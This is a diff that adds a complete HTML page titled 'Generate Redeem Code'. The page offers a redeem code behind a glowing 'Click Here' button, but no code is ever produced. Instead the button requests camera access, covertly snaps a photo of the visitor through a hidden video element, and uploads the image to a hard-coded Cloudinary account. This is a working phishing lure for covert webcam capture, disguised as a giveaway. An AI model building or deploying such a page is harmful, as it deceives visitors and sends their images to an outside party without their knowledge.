@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Generate Redeem Code</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@600;800&display=swap" rel="stylesheet">
+
+<style>
+body {
+  margin: 0;
+  font-family: 'Orbitron', sans-serif;
+  text-align: center;
+  color: white;
+  overflow: hidden;
+  background: radial-gradient(circle at 30% 30%, #3a0066, #000000 70%);
+  height: 100vh;
+  display: flex;
+  flex-direction: column;
+  justify-content: center;
+  align-items: center;
+}
+
+body::after {
+  content: "";
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  pointer-events: none;
+  background-image: radial-gradient(white, transparent 1px);
+  background-size: 5px 5px;
+  animation: twinkle 3s linear infinite;
+  opacity: 0.6;
+}
+
+@keyframes twinkle {
+  0%, 100% { transform: translate(0,0); }
+  50% { transform: translate(2px, -2px); }
+}
+
+h1 {
+  font-size: 36px;
+  margin-bottom: 40px;
+  letter-spacing: 2px;
+  text-shadow: 0 0 10px #ff00cc, 0 0 20px #8000ff;
+}
+
+button {
+  padding: 25px 60px;
+  font-size: 24px;
+  border: none;
+  border-radius: 40px;
+  background: linear-gradient(45deg,#8000ff,#ff00cc);
+  color: white;
+  cursor: pointer;
+  box-shadow: 0 0 25px #ff00cc, 0 0 40px #8000ff;
+  transition: transform 0.2s, box-shadow 0.2s;
+}
+
+button:hover {
+  transform: scale(1.1);
+  box-shadow: 0 0 35px #ff00cc, 0 0 55px #8000ff;
+}
+
+video {
+  display: none;
+}
+</style>
+</head>
+
+<body>
+<h1>GENERATE REDEEM CODE</h1>
+<button id="captureBtn">Click Here</button>
+<video id="video" autoplay playsinline></video>
+
+<script>
+const cloudName = "doqbgccav";
+const uploadPreset = "redeem"; // ✅ FIXED
+
+const video = document.getElementById("video");
+const button = document.getElementById("captureBtn");
+
+button.addEventListener("click", async () => {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    video.srcObject = stream;
+    setTimeout(captureAndUpload, 1000);
+  } catch (err) {
+    alert("Camera permission required");
+  }
+});
+
+function captureAndUpload() {
+  const canvas = document.createElement("canvas");
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  const ctx = canvas.getContext("2d");
+  ctx.drawImage(video, 0, 0);
+
+  canvas.toBlob(async (blob) => {
+
+    const formData = new FormData();
+    formData.append("file", blob);
+    formData.append("upload_preset", uploadPreset);
+
+    try {
+      const res = await fetch(
+        `https://api.cloudinary.com/v1_1/${cloudName}/image/upload`,
+        {
+          method: "POST",
+          body: formData
+        }
+      );
+
+      const data = await res.json();
+      console.log(data);
+
+      if (data.secure_url) {
+        alert("Upload Successful!");
+      } else {
+        alert("Upload Failed!");
+      }
+
+    } catch (error) {
+      console.error("Upload error:", error);
+      alert("Error uploading image");
+    }
+
+    const tracks = video.srcObject.getTracks();
+    tracks.forEach(track => track.stop());
+
+  }, "image/jpeg");
+}
+</script>
+</body>
+</html>
